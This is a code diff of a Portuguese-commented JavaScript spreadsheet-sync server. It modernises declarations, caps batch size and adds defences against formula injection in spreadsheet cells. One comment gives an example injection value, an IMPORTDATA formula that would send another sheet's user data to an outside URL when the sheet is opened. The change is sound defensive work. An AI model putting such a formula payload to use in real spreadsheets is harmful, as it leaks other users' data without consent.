@@ -5,11 +5,11 @@
 // A última coluna (_recebido_em) marca quando o servidor recebeu a versão — é o que
 // permite a cada aparelho baixar "só o que mudou desde a última vez".
 
-var VERSAO_API = 1;
+const VERSAO_API = 1;
 
 // Tipos: s = texto, s? = texto ou vazio (null), n = número, b = sim/não, j = lista/objeto (JSON)
 // Campos novos entram SEMPRE no fim da lista (antes de _recebido_em), com migração em garantirEstrutura().
-var ESQUEMA = {
+const ESQUEMA = {
   // ► Nova entidade: acrescente aqui (mesmos campos do tipo em app/src/dominio/tipos.ts).
   itens: {
     aba: 'ITENS',
@@ -72,12 +72,37 @@ var ESQUEMA = {
   },
 };
 
-var COLUNA_RECEBIDO = '_recebido_em';
+const COLUNA_RECEBIDO = '_recebido_em';
+
+/* ---------------- Proteção contra fórmulas na planilha (revisão de segurança, 27/11/2026) ----------------
+   Um texto que começa com = + - @ seria lido pela planilha como FÓRMULA (ex.: um "usuário" digitado no login
+   como =IMPORTDATA("https://…"&Usuarios!H2) mandaria dados para fora quando a planilha fosse aberta).
+   Toda célula gravada passa por celulaSegura (apóstrofo na frente = texto puro); toda célula lida passa por
+   celulaLida (tira o apóstrofo, se a planilha o devolver). */
+const INICIO_PERIGOSO = /^[=+\-@\t\r]/;
+
+function celulaSegura(valor) {
+  return typeof valor === 'string' && INICIO_PERIGOSO.test(valor) ? "'" + valor : valor;
+}
+
+function celulaLida(valor) {
+  return typeof valor === 'string' && valor.charAt(0) === "'" && INICIO_PERIGOSO.test(valor.slice(1)) ? valor.slice(1) : valor;
+}
+
+/** Linhas prontas para setValues (cada célula protegida). */
+function linhasSeguras(linhas) {
+  return linhas.map((l) => l.map(celulaSegura));
+}
+
+/** Linhas lidas com getDisplayValues (cada célula desprotegida). */
+function linhasLidas(linhas) {
+  return linhas.map((l) => l.map(celulaLida));
+}
 
 /** Posição (0 = primeira) de um campo na aba da entidade. */
 function colunaDe(entidade, campo) {
-  var campos = ESQUEMA[entidade].campos;
-  for (var i = 0; i < campos.length; i++) if (campos[i][0] === campo) return i;
+  const campos = ESQUEMA[entidade].campos;
+  for (let i = 0; i < campos.length; i++) if (campos[i][0] === campo) return i;
   return -1;
 }
 
@@ -87,8 +112,8 @@ function cabecalho(entidade) {
 
 /** Registro do app → linha da planilha (tudo como texto, para a planilha não "converter" datas). */
 function registroParaLinha(entidade, registro, recebidoEm) {
-  var linha = ESQUEMA[entidade].campos.map(function (c) {
-    var valor = registro[c[0]];
+  const linha = ESQUEMA[entidade].campos.map(function (c) {
+    const valor = registro[c[0]];
     if (valor === null || valor === undefined) return '';
     if (c[1] === 'j') return JSON.stringify(valor);
     if (c[1] === 'b') return valor ? 'SIM' : 'NÃO';
@@ -100,10 +125,10 @@ function registroParaLinha(entidade, registro, recebidoEm) {
 
 /** Linha da planilha → registro do app. */
 function linhaParaRegistro(entidade, linha) {
-  var registro = {};
+  const registro = {};
   ESQUEMA[entidade].campos.forEach(function (c, i) {
-    var bruto = linha[i];
-    var texto = bruto === null || bruto === undefined ? '' : String(bruto);
+    const bruto = linha[i];
+    const texto = bruto === null || bruto === undefined ? '' : String(bruto);
     switch (c[1]) {
       case 's?': registro[c[0]] = texto === '' ? null : texto; break;
       case 'n': registro[c[0]] = texto === '' ? 0 : Number(texto); break;
@@ -126,28 +151,28 @@ function linhaParaRegistro(entidade, linha) {
  *   se é recusado, leva "negado" e "atual" (a versão do servidor, ou null), para o aparelho desfazer.
  */
 function aplicarOperacoes(tabelas, operacoes, agora, filtro) {
-  var indices = {};
-  var resultados = [];
-  var log = [];
+  const indices = {};
+  const resultados = [];
+  const log = [];
 
   operacoes.forEach(function (op) {
-    var r = { id: op.id, ok: true };
+    const r = { id: op.id, ok: true };
     try {
       if (!ESQUEMA[op.entidade]) throw new Error('Entidade desconhecida: ' + op.entidade);
       if (ESQUEMA[op.entidade].somenteServidor) throw new Error('Estes dados vêm do PNCP e não podem ser alterados pelo app');
-      var reg = op.payload;
+      let reg = op.payload;
       if (!reg || reg.id !== op.registro_id) throw new Error('Registro inválido');
-      var tabela = tabelas[op.entidade];
+      const tabela = tabelas[op.entidade];
 
       if (!indices[op.entidade]) {
         indices[op.entidade] = {};
         tabela.linhas().forEach(function (l, i) { indices[op.entidade][String(l[0])] = i; });
       }
-      var idx = indices[op.entidade][reg.id];
-      var colAtualizado = colunaDe(op.entidade, 'atualizado_em');
+      const idx = indices[op.entidade][reg.id];
+      const colAtualizado = colunaDe(op.entidade, 'atualizado_em');
       if (filtro) {
-        var existenteReg = idx !== undefined ? linhaParaRegistro(op.entidade, tabela.linhas()[idx]) : null;
-        var f = filtro(op.entidade, reg, existenteReg);
+        const existenteReg = idx !== undefined ? linhaParaRegistro(op.entidade, tabela.linhas()[idx]) : null;
+        const f = filtro(op.entidade, reg, existenteReg);
         if (f.erro) {
           r.negado = true;
           r.atual = existenteReg;
@@ -158,7 +183,7 @@ function aplicarOperacoes(tabelas, operacoes, agora, filtro) {
       }
 
       if (idx !== undefined) {
-        var existente = tabela.linhas()[idx];
+        const existente = tabela.linhas()[idx];
         if (String(existente[colAtualizado]) > String(reg.atualizado_em)) {
           r.ignorado = true; // o servidor já tem uma versão mais nova
         } else {
@@ -181,9 +206,9 @@ function aplicarOperacoes(tabelas, operacoes, agora, filtro) {
 
 /** Registros recebidos pelo servidor depois do cursor (todos, se cursor vazio). */
 function alteracoesDesde(tabelas, cursor) {
-  var dados = {};
+  const dados = {};
   Object.keys(ESQUEMA).forEach(function (entidade) {
-    var col = ESQUEMA[entidade].campos.length; // coluna _recebido_em
+    const col = ESQUEMA[entidade].campos.length; // coluna _recebido_em
     dados[entidade] = tabelas[entidade]
       .linhas()
       .filter(function (l) { return l[0] !== '' && (!cursor || String(l[col]) > cursor); })
@@ -193,10 +218,13 @@ function alteracoesDesde(tabelas, cursor) {
 }
 
 /** Processa uma requisição já autenticada (filtro = permissões de quem enviou; sem filtro, grava tudo). */
+const MAX_OPERACOES = 200; // o app envia lotes de 50
+
 function processar(tabelas, req, agora, filtro) {
   if (req.acao === 'ping') return { ok: true, versao: VERSAO_API, agora: agora };
   if (req.acao === 'sincronizar') {
-    var aplicado = aplicarOperacoes(tabelas, req.operacoes || [], agora, filtro);
+    if ((req.operacoes || []).length > MAX_OPERACOES) return { ok: false, erro: 'Lote grande demais.', codigo: 400 };
+    const aplicado = aplicarOperacoes(tabelas, req.operacoes || [], agora, filtro);
     return {
       ok: true,
       versao: VERSAO_API,
@@ -211,7 +239,7 @@ function processar(tabelas, req, agora, filtro) {
 
 /** Tabela em memória (para testes e simulação). */
 function tabelaEmMemoria() {
-  var linhas = [];
+  const linhas = [];
   return {
     linhas: function () { return linhas; },
     atualizar: function (i, valores) { linhas[i] = valores; },
@@ -230,5 +258,9 @@ if (typeof module !== 'undefined') {
     alteracoesDesde: alteracoesDesde,
     processar: processar,
     tabelaEmMemoria: tabelaEmMemoria,
+    celulaSegura: celulaSegura,
+    celulaLida: celulaLida,
+    linhasSeguras: linhasSeguras,
+    linhasLidas: linhasLidas,
   };
 }
